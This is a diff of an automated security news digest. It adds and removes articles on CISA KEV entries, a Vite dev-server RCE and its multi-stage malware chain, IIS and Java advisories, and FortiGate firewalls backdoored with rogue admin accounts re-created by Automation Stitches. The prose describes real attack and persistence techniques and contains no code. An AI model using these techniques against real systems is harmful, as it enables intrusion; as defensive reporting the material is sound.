@@ -1,7 +1,52 @@
-# CI Overwatch digest: 2026-12-13 21:22 PHT
-1747 articles, grouped by category. Each article: heading with link, date · source · vendor, summary, then the full article text.
+# CI Overwatch digest: 2026-12-14 01:08 PHT
+1737 articles, grouped by category. Each article: heading with link, date · source · vendor, summary, then the full article text.
 
-## Vulnerabilities & Patching (479)
+## Vulnerabilities & Patching (478)
+### [U.S. CISA adds Vite flaw to its Known Exploited Vulnerabilities catalog](https://securityaffairs.com/205403/security/u-s-cisa-adds-vite-flaw-to-its-known-exploited-vulnerabilities-catalog.html)
+2026-12-13 · Security Affairs
+
+> Palo Alto Networks Unit 42 observed attackers exploiting publicly accessible Vite development servers to deploy a multi-stage malware infection
+
+U.S. CISA adds Vite vulnerability CVE-2026-140097 to its Known Exploited Vulnerabilities catalog.
+
+The U.S. Cybersecurity and Infrastructure Security Agency (CISA) added a Vite flaw, tracked as CVE-2026-140097 (CVSS score of 9.1), to its Known Exploited Vulnerabilities (KEV) catalog.
+
+CVE-2026-140097 is a critical remote code execution vulnerability affecting Vite, an open-source development framework widely used in JavaScript projects. The vulnerability is caused by improper encoding and escaping of module identifiers in Vite’s development server. It allows unauthenticated remote attackers to execute arbitrary code on systems running an exposed, vulnerable Vite development server. The flaw can also be exploited to read sensitive files from the affected server.
+
+The flaw affects the handling of specially crafted identifiers associated with two virtual modules:
+
+__vite-browser-external
+
+__vite-optional-peer-dep
+
+Vite fails to properly escape request-derived identifiers before embedding them in generated JavaScript. An attacker can exploit this behavior by sending specially crafted HTTP requests containing malicious module references.
+
+The vulnerability can allow an unauthenticated attacker to bypass the development server’s filesystem restrictions, access files outside the permitted directories and ultimately execute arbitrary code within the server process.
+
+It is important to highlight that the vulnerability affects the development server, not applications built with Vite and deployed as ordinary production artifacts. The principal exposure concerns development environments whose Vite servers are accessible over a network, including instances inadvertently exposed to the public Internet.
+
+The vulnerability was disclosed on November 30, 2026.
+
+Palo Alto Networks Unit 42 observed attackers exploiting publicly accessible Vite development servers to deploy a multi-stage malware infection.
+
+“We observed in-the-wild exploitation of CVE-2026-140097 in public-facing vulnerable ViteJS dev servers.” reads the report published by Palo Alto Networks Unit 42. “Attackers target reverse proxies or exposed Vite dev servers (–host / server[.]host).— Exploit GHSA-p4f5-76q4-ffq7 via unauthenticated HTTP GET with unescaped virtual-module injection.”
+
+After exploiting CVE-2026-140097 through unauthenticated HTTP requests, attackers bypassed filesystem restrictions, executed commands and performed system reconnaissance. They then downloaded cellbudget.exe, a Rust-based loader disguised as a battery-management application. The executable concealed encrypted shellcode inside battery chemistry data tables, using steganography. It decrypted the payload and executed it directly in memory, deploying a customized 64-bit Havoc Demon implant. The malware established encrypted HTTPS communications with its command-and-control server, disguising traffic as Kubernetes API requests.
+
+Researchers also identified a further deployment stage involving a malicious DLL, process hollowing and tools for privilege escalation, including modified versions of GodPotato. Additional infrastructure hosted a dropper designed to install a kernel-mode driver. Unit 42 has not attributed the campaign to any known cybercrime group or state-sponsored actor. Its scope, victims and ultimate objectives remain unknown.
+
+According to Binding Operational Directive (BOD) 22-01: Reducing the Significant Risk of Known Exploited Vulnerabilities, FCEB agencies have to address the identified vulnerabilities by the due date to protect their networks against attacks exploiting the flaws in the catalog.
+
+Experts also recommend that private organizations review the Catalog and address the vulnerabilities in their infrastructure.
+
+CISA orders federal agencies to fix the flaw by December 14, 2026.
+
+Follow me on Twitter: @securityaffairs and Facebook and Mastodon
+
+Pierluigi Paganini
+
+(SecurityAffairs – hacking, CISA)
+
 ### [Week in review: Microsoft rushes fix for new IIS flaw under attack, HCP Terraform breached](https://www.helpnetsecurity.com/2026/12/13/week-in-review-microsoft-rushes-fix-for-new-iis-flaw-under-attack-hcp-terraform-breached/)
 2026-12-13 · Help Net Security
 
@@ -3063,168 +3108,6 @@ On Thursday, the US cybersecurity agency CISA added the security defect to its K
 
 CVE-2026-105519 is the third IIS flaw to make the headlines over the past three days, after NemesIIS, a .NET Framework flaw exploited hours after disclosure, and IIS2Bleed, a high-severity issue exposing ASP.NET machineKey values. IIS2Bleed has not been exploited, but could be chained to achieve RCE.
 
-### [Vulnerability Findings Management and Remediation Tracking Tools: What Earns a Ticket, and What Closes One?](https://securityaffairs.com/205244/security/vulnerability-findings-management-and-remediation-tracking-tools-what-earns-a-ticket-and-what-closes-one.html)
-2026-12-11 · Security Affairs
-
-> If you report that your team closed 80% of its critical vulnerability tickets last quarter, leadership could reasonably interpret that as an 80% reduction in the critical...
-
-Closing a ticket doesn’t prove a vulnerability is fixed. Only successful retesting confirms remediation and provides evidence that the fix works.
-
-Vulnerability findings management and remediation tracking tools are systems that collect findings from scanners and tests, turn them into owned tickets, and report how fast those tickets close.
-
-They give security leaders a way to monitor remediation across teams, spot overdue work, and report progress to management. However, a closed ticket doesn’t mean someone fixed the vulnerability.
-
-There are two important decisions. What evidence justified opening the ticket, and what evidence justified closing it? Most systems record both decisions without testing either.
-
-Findings management and remediation tracking tools help teams consolidate vulnerability data, assign ownership, and monitor remediation deadlines.
-
-Closure rates usually measure how many tickets have moved to a closed status. They don’t automatically show how many vulnerabilities have been fixed.
-
-A security finding earns a remediation ticket when testing or other technical evidence validates its impact. Unverified findings need a separate status.
-
-Closure requires a successful retest against the affected target, with the results attached to the record.
-
-What do findings management and remediation tracking tools do?
-
-Several types of tools support vulnerability remediation, although they approach the work differently.
-
-Ticketing platforms such as Jira and ServiceNow handle assignment, deadlines, escalations, and workflow status. They help security teams establish who owns a vulnerability and whether remediation has missed its service-level agreement (SLA). ServiceNow’s Vulnerability Response capabilities also support vulnerability-specific assignment rules and remediation tracking.
-
-UVM platforms such as Nucleus Security bring findings from different scanners and security tools into one place. They help teams identify duplicate findings, reconcile asset information, and coordinate remediation. This is useful when several scanners flag the same vulnerability and the security team needs to avoid creating multiple tickets for the same problem.
-
-Vulnerability scanners with findings management capabilities include Qualys VMDR, Tenable Vulnerability Management, and Rapid7 InsightVM. These products identify vulnerabilities and provide ways to investigate findings, monitor their status, and organize remediation work.
-
-Some tools support automated verification after remediation. They can trigger a new scan or repeat the original tests to check whether the vulnerability has been fixed. A finding should be marked as closed only when this retest confirms that the original issue can no longer be reproduced and the result is documented.
-
-These capabilities deserve credit. Buyers should examine exactly what the verification covers, particularly whether it checks for the original exploitable condition.
-
-The question to ask every vendor is: who or what changes a ticket’s status, and what evidence supports that change?
-
-What does your ticket closure rate measure?
-
-If you report that your team closed 80% of its critical vulnerability tickets last quarter, leadership could reasonably interpret that as an 80% reduction in the critical vulnerabilities. However, the figure could include tickets that were marked complete, duplicate findings dismissed by analysts, or vulnerabilities that someone accepted that weren’t fixed.
-
-The way you calculate closure rates also makes a difference. Are you comparing tickets opened and closed during the quarter, or tracking how many findings from an earlier period have been resolved? Those two approaches can produce very different results.
-
-Neither calculation establishes that the vulnerabilities disappeared.
-
-This creates problems when management or an auditor asks for evidence. A ticket might show that an engineer deployed a patch three months ago. If nobody subsequently tested the affected system, the team cannot demonstrate that the patch worked.
-
-It’s not just individual tickets. In a July 2026 survey of 201 security and compliance practitioners, 51.2% believed their company’s certification continuously reflected its security posture. Some 41.8% believed it reflected reality well only immediately after an assessment.
-
-The survey didn’t measure remediation closure rates. It did, however, expose concerns about how well evidence stays current between assessments.
-
-For a security leader, reopening a supposedly resolved critical finding during an audit creates an uncomfortable conversation. The original closure report has already gone to management. Now someone must explain why the evidence didn’t support it.
-
-What makes a security finding earn a ticket?
-
-Every scanner finding deserves attention. That doesn’t mean every detection warrants an engineering ticket immediately.
-
-A scanner might report a vulnerable component in a container image. Before assigning a developer to remediate it, the security team needs to establish if the affected component exists in the deployed application and whether the vulnerable functionality is accessible.
-
-In another case, a controlled exploitation attempt might demonstrate that an attacker can execute commands on an exposed service. That finding already has strong technical evidence supporting remediation.
-
-Both findings need a place in the findings management system, but their validation statuses are different.
-
-An effective admission process establishes if the reported weakness actually affects the target. Evidence might come from exploit validation, a reproducible application response, or a technical check confirming the vulnerable condition.
-
-Exploit validation isn’t always safe or practical on a production system. Some findings need manual investigation, and an urgent vulnerability may require containment before the team has confirmed whether exploitation is possible.
-
-But what happens to the findings nobody has verified? They won’t just disappear from the system, and they won’t automatically become engineering tickets either. Keep them marked Unverified until someone has enough evidence to make a decision.
-
-Remediation reporting is affected, too. If the team opens 100 tickets based on scanner detections but ends up dismissing 30 as false positives, closing those tickets gives remediation figures a boost without fixing anything.
-
-When evaluating a tool, check whether validation and severity are recorded separately, and if that information carries into Jira or whichever ticketing system you use. You also need to see the findings that are still waiting for investigation and how long they’ve been there.
-
-What closes a ticket?
-
-A developer fixes a vulnerable endpoint and marks the Jira ticket Done. The deployment succeeds, and the next dashboard refresh shows one fewer outstanding critical findings. However, nobody checked if the vulnerability is still exploitable.
-
-Until that happens, the team has evidence of remediation activity but limited evidence of the outcome.
-
-A successful retest against the affected live target provides stronger grounds for closure. The test must examine the original vulnerable condition using an appropriate, authorized method and preserve enough evidence to show what changed.
-
-The retest shows whether the original vulnerability is still there and what has changed since the fix. But the test itself needs to run properly. If the scanner can’t authenticate or reach the affected service, a missing finding doesn’t say much.
-
-Developers can mark their work complete, but the vulnerability stays Awaiting Verification until a retest confirms it has been fixed. If the same weakness crops up again, the ticket stays open. If the business decides to accept the risk, that decision needs its own status instead of counting it as a successful fix.
-
-For example, Pentest-Tools.com’s findings management can retain findings supported by exploitation evidence from its Sniper tool. After remediation, the security team can rerun the same scan profile against the target to produce a before-and-after record. The workspace retains finding status and verification history.
-
-Its Jira integration sends findings with supporting evidence and a link to the source record, either manually or through notification rules available on every paid plan. Findings marked False Positive, Accepted, or Ignored aren’t sent.
-
-Jira tracks the remediation work, while Pentest-Tools.com provides the evidence that the vulnerability has been fixed. The team needs to make sure a ticket marked Done in Jira doesn’t count as a verified fix until that retest has passed.
-
-How do you judge a security testing tool against both gates?
-
-Ask vendors to demonstrate the entire workflow using a real security finding.
-
-A useful product demonstration starts with a scanner finding that nobody has validated. Check if the tool keeps it separate from confirmed vulnerabilities, even when the scanner labels it critical.
-
-Then mark a remediation ticket done without retesting the affected system. If the dashboard immediately counts it as closed, you’ve found a weakness in the reporting flow.
-
-The same applies to accepted risks and false positives. They may be resolved administratively, but they won’t inflate the number of vulnerabilities reported as successfully remediated.
-
-An auditor may ask why a critical finding was closed six months ago. The team can retrieve the original evidence, see who changed its status, and find the successful retest. If an earlier retest failed, that result will still be there.
-
-MSPs and MSSPs face an additional reporting challenge: each client’s leadership reads its own closure rate, so verification records and reporting rules must remain clear for each customer.
-
-Two compliance requirements reinforce the value of this evidence:
-
-ISO/IEC 27001:2022 Annex A.8.8 covers technical vulnerability management. A ticket marked Done is weaker audit evidence than a successful retest.
-
-NIS2 Article 21(2)(f) requires covered organizations to assess whether their cybersecurity risk management measures are effective. Retesting provides evidence of whether a particular vulnerability has been fixed.
-
-Security leaders already have plenty of dashboards showing how quickly teams close tickets. The more useful measure is how many confirmed vulnerabilities passed a successful retest.
-
-Count only retest-verified closures, and ask how many of last quarter’s closed criticals have a retest attached.
-
-About the author: Joe Pettit, Managing Director at Bora
-
-Follow me on Twitter: @securityaffairs and Facebook and Mastodon
-
-Pierluigi Paganini
-
-(SecurityAffairs – hacking, ticket)
-
-### [U.S. CISA adds JetBrains TeamCity, Fortinet, and Palo Alto Networks PAN-OS flaws to its Known Exploited Vulnerabilities catalog](https://securityaffairs.com/205223/hacking/u-s-cisa-adds-jetbrains-teamcity-fortinet-and-palo-alto-networks-pan-os-flaws-to-its-known-exploited-vulnerabilities-catalog.html)
-2026-12-11 · Security Affairs · Palo Alto Networks
-
-> Microsoft released an emergency, out-of-band security update on December 10 after attackers began exploiting the vulnerability
-
-U.S. Cybersecurity and Infrastructure Security Agency (CISA) adds JetBrains TeamCity, Fortinet, Microsoft Windows, and Palo Alto Networks PAN-OS flaws to its Known Exploited Vulnerabilities catalog.
-
-The U.S. Cybersecurity and Infrastructure Security Agency (CISA) added the following flaws to its Known Exploited Vulnerabilities (KEV) catalog:
-
-CVE-2026-0342 Palo Alto PAN-OS Improper Verification of Cryptographic Signature Vulnerability
-
-CVE-2026-105519 Microsoft Windows Improper Resolution of Path Equivalence Vulnerability
-
-CVE-2026-136858 JetBrains TeamCity Authorization Bypass Through User-Controlled Key Vulnerability
-
-CVE-2026-147577 Fortinet FortiAnalyzer and FortiManager Improper Authentication Vulnerability
-
-The first flaw, tracked as CVE-2026-0342 (CVSS score of 8.3), affects Palo Alto Networks PAN-OS firewalls and Panorama appliances. It is an improper verification of cryptographic signatures vulnerability in the SAML authentication feature. An unauthenticated remote attacker can send specially crafted SAML responses to cause a denial-of-service (DoS) condition, forcing affected firewalls to reboot and enter maintenance mode. The flaw can also allow attackers to make unauthorized requests from the firewall to internal services. Palo Alto Networks has confirmed that attackers are attempting to exploit unpatched devices. The company has not attributed the activity to any specific threat actor. security.paloaltonetworks.com
-
-The second flaw, tracked as CVE-2026-105519 (CVSS score of 8.1), affects Microsoft Windows and Internet Information Services (IIS). It is an improper resolution of path equivalence vulnerability that allows an unauthenticated attacker to execute code remotely over a network by bypassing application access restrictions. Microsoft released an emergency, out-of-band security update on December 10 after attackers began exploiting the vulnerability. The attacks could allow threat actors to access sensitive information, disrupt services or take control of vulnerable servers, depending on their configuration. Microsoft has not publicly attributed the attacks to any specific threat actor or group. CVE Brief+1
-
-The third flaw, tracked as CVE-2026-136858 (CVSS score of 9.1), affects JetBrains TeamCity, a continuous integration and continuous delivery (CI/CD) platform. The vulnerability is an authorization bypass during build agent registration that could allow an unauthenticated attacker to take over authorized build agents. Successful exploitation could compromise the integrity and confidentiality of the build process, potentially exposing source code and enabling attackers to interfere with software development workflows. The vulnerability affects TeamCity versions before 2026.3, 2026.2.3 and 2026.1.7. There are currently no publicly confirmed exploitation cases, and no threat actors have been associated with the flaw. CVE Brief+1
-
-The fourth flaw, tracked as CVE-2026-147577 (CVSS score of 9.6), affects Fortinet FortiAnalyzer, FortiManager and their cloud versions. It is an improper authentication vulnerability that allows unauthenticated remote attackers to execute unauthorized code or commands by sending specially crafted HTTP or HTTPS requests. Fortinet confirmed that attackers have exploited the vulnerability in the wild against FortiManager devices. The company has not disclosed further details about the attacks or attributed them to any specific threat actor. Fortinet addressed the issue in versions 8.0.3 and 7.6.9. SecurityWeek+2
-
-None of the four vulnerabilities has been publicly attributed to a named threat actor. Exploitation has been confirmed for Palo Alto PAN-OS, Microsoft IIS and Fortinet products. For JetBrains TeamCity, no exploitation has been publicly confirmed in the sources reviewed.
-
-According to Binding Operational Directive (BOD) 22-01: Reducing the Significant Risk of Known Exploited Vulnerabilities, FCEB agencies have to address the identified vulnerabilities by the due date to protect their networks against attacks exploiting the flaws in the catalog.
-
-Experts also recommend that private organizations review the Catalog and address the vulnerabilities in their infrastructure.
-
-CISA has ordered U.S. federal civilian agencies to address the vulnerabilities by two different deadlines. Agencies must remediate CVE-2026-136858 (JetBrains TeamCity) and CVE-2026-147577 (Fortinet FortiAnalyzer and FortiManager) by December 13, 2026, while CVE-2026-0342 (Palo Alto PAN-OS) must be fixed by December 24, 2026.
-
-Follow me on Twitter: @securityaffairs and Facebook and Mastodon
-
-Pierluigi Paganini
-
-(SecurityAffairs – hacking, CISA)
-
 ### [Citrix Patches Six Critical NetScaler Flaws That Could Allow RCE and Authentication Bypass](https://thehackernews.com/2026/12/citrix-patches-six-critical-netscaler.html)
 2026-12-11 · The Hacker News
 
@@ -3692,25 +3575,6 @@ Prevent malicious network traffic with packet inspection (IPS).
 
 Where possible, switch on the XDR trial. It lets you hunt with the Threat Hunt Assistant (see below). If you have issues, contact support.
 
-### [Microsoft IIS Security Vulnerability (CVE-2026-105519)](https://sec.okta.com/articles/2026/12/microsoft-iis-security-vulnerability-cve-2026-105519/)
-2026-12-11 · Okta Blog · Okta
-
-> Microsoft released an out-of-band security update for a critical vulnerability, CVE-2026-105519, in IIS
-
-What happened?
-
-Microsoft released an out-of-band security update for a critical vulnerability, CVE-2026-105519, in IIS.
-
-Okta’s response
-
-Our Security team has reviewed Microsoft’s IIS security advisory (CVE-2026-105519) published on December 10, 2026, and confirmed that neither Okta nor Auth0 production environments are affected. Exploitation relies on specific components and configurations that are not present within our architecture.
-
-Action for Okta IWA Web Agent Customers
-
-Customers who run the Okta IWA Web Agent should apply the latest Microsoft Windows security updates to all Windows servers that host the agent. Since the Okta IWA Web Agent operates on Microsoft IIS (a Windows feature) and relies on the Microsoft .NET Framework and ASP.NET, maintaining host server updates is required to mitigate underlying platform vulnerabilities.
-
-Last Update: December 11, 2026, at 3:49 PM PST
-
 ### [NemesIIS (CVE-2026-142748): Remote code execution in IIS](https://securitylabs.datadoghq.com/articles/nemesiis-exploitation-and-detection/)
 2026-12-11 · Datadog Security Labs
 
@@ -3925,6 +3789,25 @@ ssl[.]aaaaaaaa[.]cyou
 WinRAR SFX + NSSM miner (jer1.exe)
 
 DNS lookup observed during Audisrvv NSSM miner installation
+
+### [Microsoft IIS Security Vulnerability (CVE-2026-105519)](https://sec.okta.com/articles/2026/12/microsoft-iis-security-vulnerability-cve-2026-105519/)
+2026-12-11 · Okta Blog · Okta
+
+> Microsoft released an out-of-band security update for a critical vulnerability, CVE-2026-105519, in IIS
+
+What happened?
+
+Microsoft released an out-of-band security update for a critical vulnerability, CVE-2026-105519, in IIS.
+
+Okta’s response
+
+Our Security team has reviewed Microsoft’s IIS security advisory (CVE-2026-105519) published on December 10, 2026, and confirmed that neither Okta nor Auth0 production environments are affected. Exploitation relies on specific components and configurations that are not present within our architecture.
+
+Action for Okta IWA Web Agent Customers
+
+Customers who run the Okta IWA Web Agent should apply the latest Microsoft Windows security updates to all Windows servers that host the agent. Since the Okta IWA Web Agent operates on Microsoft IIS (a Windows feature) and relies on the Microsoft .NET Framework and ASP.NET, maintaining host server updates is required to mitigate underlying platform vulnerabilities.
+
+Last Update: December 11, 2026, at 3:49 PM PST
 
 ### [How Mozilla used GPT-6 Cyber to find 146 Firefox bugs](https://openai.com/business/customer-stories/mozilla-firefox-security)
 2026-12-11 · OpenAI Blog
@@ -47579,19 +47462,6 @@ Support Contacts
 
 Support contacts must be reasonably proficient in the use of information technology, the software they have purchased from Tenable, and familiar with the customer resources that are monitored by means of the software. Support contacts must speak English and conduct support requests in English. Support contacts must provide information reasonably requested by Tenable for the purpose of reproducing any Error or otherwise resolving a support request.
 
-### [Java4Shell: Oracle Java Security Updates & OpenJDK Advisory (CVE-2026-114938)](https://sec.okta.com/articles/2026/11/oracle-java-security-updates-openjdk-advisory-cve-2026-114938/)
-2026-11-17 · Okta Blog · Okta
-
-> Oracle Java Security Updates & OpenJDK Advisory (CVE-2026-114938) | Okta Security Oracle Java Security Updates & OpenJDK Advisory (CVE-2026-114938) We are aware of the OpenJDK...
-
-Oracle Java Security Updates & OpenJDK Advisory (CVE-2026-114938) | Okta Security
-
-Oracle Java Security Updates & OpenJDK Advisory (CVE-2026-114938)
-
-We are aware of the OpenJDK advisory (CVE-2026-114938) and Oracle’s newly released Java security updates.
-
-Our teams are actively investigating and will provide updates as more information becomes available.
-
 ### [Java4Shell: Remote Code Execution in OpenJDK (CVE-2026-114938)](https://securitylabs.datadoghq.com/articles/java4shell-remote-code-execution-in-openjdk-cve-2026-114938/)
 2026-11-17 · Datadog Security Labs
 
@@ -47744,6 +47614,19 @@ While this vulnerability can lead to remote code execution, its practical impact
 Applications running on processors without AVX-512 VBMI support are not affected by this vulnerability. On affected systems, denial of service is more readily achievable than reliable code execution. Attackers seeking to execute arbitrary code would need to tailor their exploits to the Java runtime and application behavior, which complicates the development of a broadly reusable exploit.
 
 These constraints give security teams a way to prioritize their response, but affected services still need prompt attention. Follow your runtime vendor’s guidance for a fixed build, including Java runtimes bundled with applications or container images. Where an update cannot be deployed immediately, disable the vulnerable decoding path as a temporary workaround.
+
+### [Java4Shell: Oracle Java Security Updates & OpenJDK Advisory (CVE-2026-114938)](https://sec.okta.com/articles/2026/11/oracle-java-security-updates-openjdk-advisory-cve-2026-114938/)
+2026-11-17 · Okta Blog · Okta
+
+> Oracle Java Security Updates & OpenJDK Advisory (CVE-2026-114938) | Okta Security Oracle Java Security Updates & OpenJDK Advisory (CVE-2026-114938) We are aware of the OpenJDK...
+
+Oracle Java Security Updates & OpenJDK Advisory (CVE-2026-114938) | Okta Security
+
+Oracle Java Security Updates & OpenJDK Advisory (CVE-2026-114938)
+
+We are aware of the OpenJDK advisory (CVE-2026-114938) and Oracle’s newly released Java security updates.
+
+Our teams are actively investigating and will provide updates as more information becomes available.
 
 ### [CVE-2026-84869 in ScreenConnect Exploited to Run Malicious Files on MSP Technician Accounts](https://www.huntress.com/blog/cve-2026-84869-screenconnect-technician-exploitation)
 2026-11-16 · Huntress Blog · Huntress
@@ -48833,7 +48716,7 @@ Accelerate patching timelines when fixes exist to account for a faster rate of v
 Build security into procurement by requiring suppliers to define support lifetimes, publish vulnerability disclosure policies, provide software bills of materials (SBOMs), and demonstrate ongoing security testing
 
 ### [Updating our coordinated vulnerability disclosure policy timelines](https://www.anthropic.com/research/coordinated-vulnerability-disclosure-timelines)
-2026-11-16 · Anthropic Research
+2026-11-16 · Anthropic Frontier Red Team
 
 > We’re shortening the disclosure window in our coordinated vulnerability disclosure (CVD) policy from 90 days to 30 days for high- and critical-severity issues, and to 45 days...
 
@@ -48856,7 +48739,51 @@ We recognize that shorter timelines may put more pressure on software maintainer
 We offer programs to help maintainers and defenders work at this new pace. Maintainers of critical open-source projects can apply to OSS Scanner, a no-cost service that periodically scans their code with our strongest models and sends them findings directly. Eligible maintainers and contributors can apply to the Claude for Open Source Program for six months of Claude Ultra at no cost. And security professionals, including open-source maintainers, can apply to our Cyber Verification Program, which tailors Claude’s safeguards to enable legitimate defensive work.
 
 
-## Attacks, Breaches & Threat Intel (438)
+## Attacks, Breaches & Threat Intel (434)
+### [SECURITY AFFAIRS MALWARE NEWSLETTER ROUND 126](https://securityaffairs.com/205420/malware/security-affairs-malware-newsletter-round-126.html)
+2026-12-13 · Security Affairs
+
+> Security Affairs Malware newsletter includes a collection of the best articles and research on malware in the international landscape Malware Newsletter Patchwork Exposed:...
+
+Security Affairs Malware newsletter includes a collection of the best articles and research on malware in the international landscape
+
+Malware Newsletter
+
+Patchwork Exposed: Revealing the Tradecraft and Operations
+
+LawfulRAT: a Rust-based macOS RAT that labels its remote control sessions as lawful support
+
+One Breach, Two Victims: Emperador Ransomware Group Pivots to Sister Company
+
+PSA: Supply Chain Compromise in ExtendThemes Ecosystem via Poisoned Notification Feeds
+
+***TURNTAG ICS Malware: What Dragos Recommends Asset Owners Look For and Do
+
+TURNTAG ICS Malware: What Dragos Recommends Asset Owners Look For and Do
+
+From Edge Appliances to Fileless Windows Residency: PLUME CASTLE Deploys FLASHHILL Bootkit and COLDSTART Memory-Only Framework
+
+Thai Opposition Leader Hacked With Paragon Spyware During 2026 Elections
+
+Walletlink: a malicious browser extension adapted for Fraud Operations
+
+Caspian Raven Targets Energy and Defense Across the Caucasus
+
+Malware Persistence and Elimination with Fractional Memory and Transmission Delays
+
+Data-Driven Self-Supervised Temporal Representation Learning for Leakage-Free Early Recognition and Behavioral Progression Analysis of Obfuscated TIBS Spyware
+
+From Malware Functions to MITRE ATT&CK Tactics: Evaluating the Capability of Large Language ModelsWindows Malware Analysis with Incomplete Evidence: Classifier Transfer Across Binaries, Sandbox Reports and Network Captures
+
+Follow me on Twitter: @securityaffairs and Facebook and Mastodon
+
+Pierluigi Paganini
+
+(SecurityAffairs – hacking, malware newsletter)
+
+### [Booz Allen Cybersecurity Benchmark Highlights Defensive AI Limitations as Autonomous Attack Capabilities Expand](https://news.google.com/rss/articles/CBMimgFBVV95cUxPYUdDY0NxU200VkFpaHJvaTVtTUw2eUVEelFqbmg2WmttVjljRXM2Q25DYWtacU9tRGRkb2pnVW9Kbi1LWUNxUTVCMl9sLXlrcFJoelNuNGtTYmdobkJZM1dXeXRWTVZjYjlVRnpsWnp5ZW5aY3E0M0NGQnl5ckJsR3FWQmhXRDVqYU4yWnFCN1lST3V0UmM1Ui1n?oc=5)
+2026-12-13 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
+
 ### [China-Linked Hackers Use Nepal-Tibet Flood Lures in Sliver Phishing Campaign Targeting Over 200](https://thehackernews.com/2026/12/china-linked-hackers-use-nepal-tibet.html)
 2026-12-13 · The Hacker News
 
@@ -49359,7 +49286,7 @@ Pierluigi Paganini
 2026-12-12 · Google News: Deloitte · Deloitte
 
 ### [Deloitte Discloses Cyberattack on US Employee Payroll Records](https://news.google.com/rss/articles/CBMiekFVX3lxTE13cThvMFJubUl2dlN4MDg4bnV2NkZTczFYNElQajNpZVpwbGNQUFpIZFN3YmZTVHl6RU9MZEs2NWFUNEpkM2hlblNibFR5V2xFR3F5UHJXWFFTM05zcnliQkxoNHBXdzFQRy1BR2thQWo0aE1FQTVqS3F3?oc=5)
-2026-12-12 · Google News: Deloitte · Deloitte
+2026-12-12 · Google News: PwC · Deloitte
 
 ### [Deloitte says US employee payroll data affected by cybersecurity incident By Reuters](https://news.google.com/rss/articles/CBMiygFBVV95cUxNUXlzQ2d1RmRodENKVEx1ZXJ5UV9ma3YybDhCTlVGVG9WYkh2RTBuRWk2MnREbTNvelVEYTg4WExQQTRsNVh4d1BFYW91UDFyci10UW12S3NKZ3FMaURwbmI1SEFydm5mSEpsRlJMcXdtUFJqY09HYlhOMUdZN0VCQ1JNem5nVDRmbElyQzN6Vjk3TVFEMlpTa21WNTRrS0NDU1J6Y0pYYWlZeTNyZC01MlhabF83NXZMbk96NDZGbkNldm5CYW1ib0N3?oc=5)
 2026-12-12 · Google News: Deloitte · Deloitte
@@ -52394,95 +52321,6 @@ See the VirusTotal analysis here. So far, only 11 vendors recognize it as malici
 
 (c) SANS Internet Storm Center. https://isc.sans.edu Creative Commons Attribution-Noncommercial 3.0 United States License.
 
-### [Exposed ransomware server reveals 238 compromised FortiGate firewalls](https://www.bleepingcomputer.com/news/security/exposed-ransomware-server-reveals-238-compromised-fortigate-firewalls/)
-2026-12-10 · Bleeping Computer · Fortinet
-
-> " Fortinet patched both authentication bypass vulnerabilities in January 2025, warning at the time that threat actors were exploiting CVE-2024-55591 as a zero-day to create...
-
-An exposed ransomware staging server has revealed a threat actor's compromise of 238 Fortinet FortiGate firewalls across 27 countries as part of a campaign to steal credentials and breach corporate networks in ransomware attacks.
-
-Cybersecurity company SOCRadar discovered the server, which it says exposed stolen firewall configurations, administrative session cookies, corporate credentials, stolen data, and previously undocumented ransomware encryptors branded as "Contracon."
-
-The researchers believe Contracon is the private ransomware brand of an affiliate who utilizes modified versions of The Gentlemen's ransomware encryptors and data theft tools associated with the Krybit ransomware operation.
-
-In a report published today, SOCRadar explains that the threat actor mistakenly exposed their working directory through an unauthenticated Python HTTP server.
-
-The exposed files, collected between October 3 and October 7, 2026, provided researchers with insight into how the threat actor maintained access to compromised firewalls and used them to infiltrate corporate networks.
-
-Backdooring FortiGate firewalls
-
-The researchers discovered stolen administrator sessions for 238 FortiGate devices and 60 exported firewall configurations on the attacker's server.
-
-However, it remains unclear how the threat actor initially gained administrative access to the devices.
-
-Faruk Sener, Senior Threat Researcher at SOCRadar, told BleepingComputer that the configurations were exported between early September and October 6, 2026, with more than half exported using rogue administrator accounts.
-
-"The operator logged in to each FortiGate’s management interface using administrator accounts and exported the full configuration," Sener told BleepingComputer.
-
-"More than half of the configurations (34 of 59) were exported with planted backdoor accounts using service-impersonating names such as "forticloud-sync". The VPN, local-user, and directory passwords were then recovered from those configurations using a FortiOS decryption script stored on the same server."
-
-The researchers found that 18 of the recovered configurations contained malicious FortiOS Automation Stitches, a feature that lets administrators automate tasks based on predefined triggers.
-
-The threat actors abused this feature to automatically restore a rogue administrator account named "forticloud-sync" and its password every day.
-
-This allowed the attackers to regain administrative access even if the rogue account was removed or had its password changed.
-
-On one device, a different variant restored two rogue administrator accounts and re-enabled external access to management services an hour after an administrator modified the firewall's configuration.
-
-However, SOCRadar could not determine when or how the firewalls were initially compromised.
-
-"What the files do not show is how the operator initially obtained administrator access. There is no exploit or brute-force tooling present on the server," Sener told BleepingComputer.
-
-"However, the backdoor account names match those observed in public reporting on the mass exploitation of FortiOS authentication-bypass vulnerabilities (CVE-2024-55591, CVE-2025-24472)."
-
-Fortinet patched both authentication bypass vulnerabilities in January 2025, warning at the time that threat actors were exploiting CVE-2024-55591 as a zero-day to create rogue administrator accounts, modify firewall configurations, and breach corporate networks through SSL VPN connections.
-
-Fortinet later disclosed the second authentication bypass vulnerability (CVE-2025-24472) in February 2025.
-
-Similar backdoor admin accounts, including "forticloud-sync," were previously reported in a March 2025 Forescout report about attacks by a threat actor tracked as Mora_001, who deployed SuperBlack ransomware.
-
-After obtaining credentials from the exported firewall configurations, the threat actor used VPN connections to infiltrate corporate networks, targeting Windows domains, virtualization platforms, and backup infrastructure.
-
-The exposed server contained tools to steal additional credentials, access VMware vCenter servers, exploit Veeam backup infrastructure, and disable endpoint security software.
-
-SOCRadar also recovered what appeared to be the preparation for a ransomware attack targeting 14 VMware ESXi hosts belonging to a textile manufacturer.
-
-The threat actor's ransomware encryptors, branded as Contracon, were available for both Windows and VMware ESXi systems and were determined to be modified versions of The Gentlemen's ransomware.
-
-The encryptors append the ".t3zkep" extension to encrypted files and create ransom notes named "README-CONTRACON.txt."
-
-SOCRadar says the threat actor also prepared Krybit's data theft malware for use in an attack targeting Malaysia's Main Place Mall, which was subsequently listed on the ransomware operation's data leak site.
-
-Because the researchers have not found a dedicated Contracon data leak site or victim list, they believe this may be a side project by an affiliate or someone linked to The Gentlemen's ransomware gang rather than a full-fledged ransomware operation.
-
